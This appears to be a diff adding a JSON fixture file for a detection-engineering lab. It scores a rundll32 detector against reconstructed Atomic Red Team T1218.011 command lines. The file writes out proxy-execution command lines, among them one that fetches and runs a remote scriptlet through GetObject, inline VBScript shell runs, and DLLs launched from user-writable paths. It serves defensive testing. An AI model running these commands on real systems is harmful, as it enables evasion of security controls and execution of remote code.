@@ -1,0 +1,536 @@
+{
+  "source_commit": "a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6",
+  "detector_sha256": "e9591badc22b7562243aab285c95d373e4fefb8d55758387bbc6180214400c8e",
+  "evidence_kind": "static reconstructed Event ID 1 fixtures, not PoC execution, not native argument tracing, not live VM results",
+  "substitution_notes": [
+    "PathToAtomicsFolder resolved to a synthetic user-profile lab path",
+    "CMD windir expanded to C:\\Windows; PowerShell percent notation left literal",
+    "PowerShell username substituted to Student; no native-shell interpretation executed",
+    "Only Rundll32 source command lines are represented; no copy operations, dependencies, child processes or network events executed or inferred"
+  ],
+  "tests": [
+    {
+      "test_number": 1,
+      "guid": "57ba4ce9-ee7a-4f27-9928-3c70c489b59d",
+      "source_name": "Rundll32 execute JavaScript Remote Payload With GetObject",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "file_url": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.011/src/T1218.011.sct"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.011/src/T1218.011.sct\").Exec();window.close();",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": true,
+            "inline_script": true,
+            "target_path": null,
+            "target_path_class": "unknown",
+            "rundll_export_style": "unknown",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "alert",
+          "rule_ids": [
+            "R1"
+          ],
+          "match_reasons": [
+            "inline script protocol"
+          ]
+        }
+      ],
+      "dependencies": 0,
+      "source_cleanup": "taskkill /IM notepad.exe /f\n"
+    },
+    {
+      "test_number": 2,
+      "guid": "638730e7-7aed-43dc-bf8c-8117f805f5bb",
+      "source_name": "Rundll32 execute VBscript command",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "command_to_execute": "calc.exe"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32 vbscript:\"\\..\\mshtml,RunHTMLApplication \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": true,
+            "target_path": null,
+            "target_path_class": "unknown",
+            "rundll_export_style": "unknown",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "alert",
+          "rule_ids": [
+            "R1"
+          ],
+          "match_reasons": [
+            "inline script protocol"
+          ]
+        }
+      ],
+      "dependencies": 0,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 3,
+      "guid": "32d1cf1b-cbc2-4c09-8d05-07ec5c83a821",
+      "source_name": "Rundll32 execute VBscript command using Ordinal number",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "command_to_execute": "calc.exe"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32 vbscript:\"\\..\\mshtml,#135 \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": true,
+            "target_path": null,
+            "target_path_class": "unknown",
+            "rundll_export_style": "unknown",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "alert",
+          "rule_ids": [
+            "R1"
+          ],
+          "match_reasons": [
+            "inline script protocol"
+          ]
+        }
+      ],
+      "dependencies": 0,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 4,
+      "guid": "d91cae26-7fc1-457b-a854-34c8aad48c89",
+      "source_name": "Rundll32 advpack.dll Execution",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "inf_to_execute": "PathToAtomicsFolder\\T1218.011\\src\\T1218.011.inf"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe advpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "advpack.dll",
+            "target_path_class": "other",
+            "rundll_export_style": "named",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "no_match",
+          "rule_ids": [],
+          "match_reasons": []
+        }
+      ],
+      "dependencies": 1,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 5,
+      "guid": "5e46a58e-cbf6-45ef-a289-ed7754603df9",
+      "source_name": "Rundll32 ieadvpack.dll Execution",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "inf_to_execute": "PathToAtomicsFolder\\T1218.011\\src\\T1218.011.inf"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe ieadvpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "ieadvpack.dll",
+            "target_path_class": "other",
+            "rundll_export_style": "named",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "no_match",
+          "rule_ids": [],
+          "match_reasons": []
+        }
+      ],
+      "dependencies": 1,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 6,
+      "guid": "41fa324a-3946-401e-bbdd-d7991c628125",
+      "source_name": "Rundll32 syssetup.dll Execution",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "inf_to_execute": "PathToAtomicsFolder\\T1218.011\\src\\T1218.011_DefaultInstall.inf"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe syssetup.dll,SetupInfObjectInstallAction DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "syssetup.dll",
+            "target_path_class": "other",
+            "rundll_export_style": "named",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "no_match",
+          "rule_ids": [],
+          "match_reasons": []
+        }
+      ],
+      "dependencies": 1,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 7,
+      "guid": "71d771cd-d6b3-4f34-bc76-a63d47a10b19",
+      "source_name": "Rundll32 setupapi.dll Execution",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "inf_to_execute": "PathToAtomicsFolder\\T1218.011\\src\\T1218.011_DefaultInstall.inf"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe setupapi.dll,InstallHinfSection DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "setupapi.dll",
+            "target_path_class": "other",
+            "rundll_export_style": "named",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "no_match",
+          "rule_ids": [],
+          "match_reasons": []
+        }
+      ],
+      "dependencies": 1,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 8,
+      "guid": "22cfde89-befe-4e15-9753-47306b37a6e3",
+      "source_name": "Execution of HTA and VBS Files using Rundll32 and URL.dll",
+      "executor": "command_prompt",
+      "source_defaults": {},
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe url.dll,OpenURL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta\"",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "url.dll",
+            "target_path_class": "other",
+            "rundll_export_style": "named",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "no_match",
+          "rule_ids": [],
+          "match_reasons": []
+        },
+        {
+          "substituted_source_line": "rundll32.exe URL.dll,FileProtocolHandler \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs\"",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "URL.dll",
+            "target_path_class": "other",
+            "rundll_export_style": "named",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "no_match",
+          "rule_ids": [],
+          "match_reasons": []
+        }
+      ],
+      "dependencies": 0,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 9,
+      "guid": "9f5d081a-ee5a-42f9-a04e-b7bdc487e676",
+      "source_name": "Launches an executable using Rundll32 and pcwutl.dll",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "exe_to_launch": "%windir%\\System32\\notepad.exe"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe pcwutl.dll,LaunchApplication C:\\Windows\\System32\\notepad.exe",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "pcwutl.dll",
+            "target_path_class": "other",
+            "rundll_export_style": "named",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "no_match",
+          "rule_ids": [],
+          "match_reasons": []
+        }
+      ],
+      "dependencies": 0,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 10,
+      "guid": "ae3a8605-b26e-457c-b6b3-2702fd335bac",
+      "source_name": "Execution of non-dll using rundll32.exe",
+      "executor": "powershell",
+      "source_defaults": {
+        "input_url": "https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1047/bin/calc.dll",
+        "input_file": "C:\\Users\\$env:username\\Downloads\\calc.png"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe C:\\Users\\Student\\Downloads\\calc.png, StartW",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "C:\\Users\\Student\\Downloads\\calc.png",
+            "target_path_class": "user_writable",
+            "rundll_export_style": "named",
+            "parent_name": "powershell.exe",
+            "parent_child_pair": "powershell.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "alert",
+          "rule_ids": [
+            "R1"
+          ],
+          "match_reasons": [
+            "module từ đường dẫn user_writable"
+          ]
+        }
+      ],
+      "dependencies": 1,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 11,
+      "guid": "9fd5a74b-ba89-482a-8a3e-a5feaa3697b0",
+      "source_name": "Rundll32 with Ordinal Value",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "input_url": "https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.010/bin/AllTheThingsx64.dll",
+        "input_file": "PathToAtomicsFolder\\T1218.010\\bin\\AllTheThingsx64.dll"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll\",#2",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll",
+            "target_path_class": "user_writable",
+            "rundll_export_style": "ordinal",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "alert",
+          "rule_ids": [
+            "R1"
+          ],
+          "match_reasons": [
+            "module từ đường dẫn user_writable; gọi export bằng ordinal"
+          ]
+        }
+      ],
+      "dependencies": 1,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 12,
+      "guid": "e4c04b6f-c492-4782-82c7-3bf75eb8077e",
+      "source_name": "Rundll32 with Control_RunDLL",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "input_url": "https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1047/bin/calc.dll",
+        "input_file": "PathToAtomicsFolder\\T1047\\bin\\calc.dll"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe shell32.dll,Control_RunDLL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll\"",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "shell32.dll",
+            "target_path_class": "other",
+            "rundll_export_style": "named",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "no_match",
+          "rule_ids": [],
+          "match_reasons": []
+        }
+      ],
+      "dependencies": 1,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 13,
+      "guid": "83a95136-a496-423c-81d3-1c6750133917",
+      "source_name": "Rundll32 with desk.cpl",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "exe_to_launch": "%windir%\\System32\\calc.exe"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe desk.cpl,InstallScreenSaver not_an_scr.scr",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "desk.cpl",
+            "target_path_class": "other",
+            "rundll_export_style": "named",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "no_match",
+          "rule_ids": [],
+          "match_reasons": []
+        }
+      ],
+      "dependencies": 0,
+      "source_cleanup": "del not_an_scr.scr"
+    },
+    {
+      "test_number": 14,
+      "guid": "2d5029f0-ae20-446f-8811-e7511b58e8b6",
+      "source_name": "Running DLL with .init extension and function",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "dll_file": "PathToAtomicsFolder\\T1218.011\\bin\\_WT.init",
+        "dll_url": "https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1218.011/bin/_WT.init"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\bin\\_WT.init,krnl",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\bin\\_WT.init",
+            "target_path_class": "user_writable",
+            "rundll_export_style": "named",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "alert",
+          "rule_ids": [
+            "R1"
+          ],
+          "match_reasons": [
+            "module từ đường dẫn user_writable"
+          ]
+        }
+      ],
+      "dependencies": 1,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 15,
+      "guid": "f3ad3c5b-1db1-45c1-81bf-d3370ebab6c8",
+      "source_name": "Rundll32 execute command via FileProtocolHandler",
+      "executor": "command_prompt",
+      "source_defaults": {
+        "command_to_execute": "calc.exe"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe url.dll,FileProtocolHandler calc.exe",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "url.dll",
+            "target_path_class": "other",
+            "rundll_export_style": "named",
+            "parent_name": "cmd.exe",
+            "parent_child_pair": "cmd.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "no_match",
+          "rule_ids": [],
+          "match_reasons": []
+        }
+      ],
+      "dependencies": 0,
+      "source_cleanup": null
+    },
+    {
+      "test_number": 16,
+      "guid": "8a7f56ee-10e7-444c-a139-0109438288eb",
+      "source_name": "Rundll32 execute payload by calling RouteTheCall",
+      "executor": "powershell",
+      "source_defaults": {
+        "exe_to_launch": "'%windir%\\System32\\calc.exe'"
+      },
+      "root_command_fixtures": [
+        {
+          "substituted_source_line": "rundll32.exe zipfldr.dll,RouteTheCall \"'%windir%\\System32\\calc.exe'\"",
+          "features": {
+            "binary_kind": "rundll32",
+            "has_url": false,
+            "inline_script": false,
+            "target_path": "zipfldr.dll",
+            "target_path_class": "other",
+            "rundll_export_style": "named",
+            "parent_name": "powershell.exe",
+            "parent_child_pair": "powershell.exe->rundll32.exe",
+            "no_arguments": false
+          },
+          "status": "no_match",
+          "rule_ids": [],
+          "match_reasons": []
+        }
+      ],
+      "dependencies": 0,
+      "source_cleanup": null
+    }
+  ]
+}
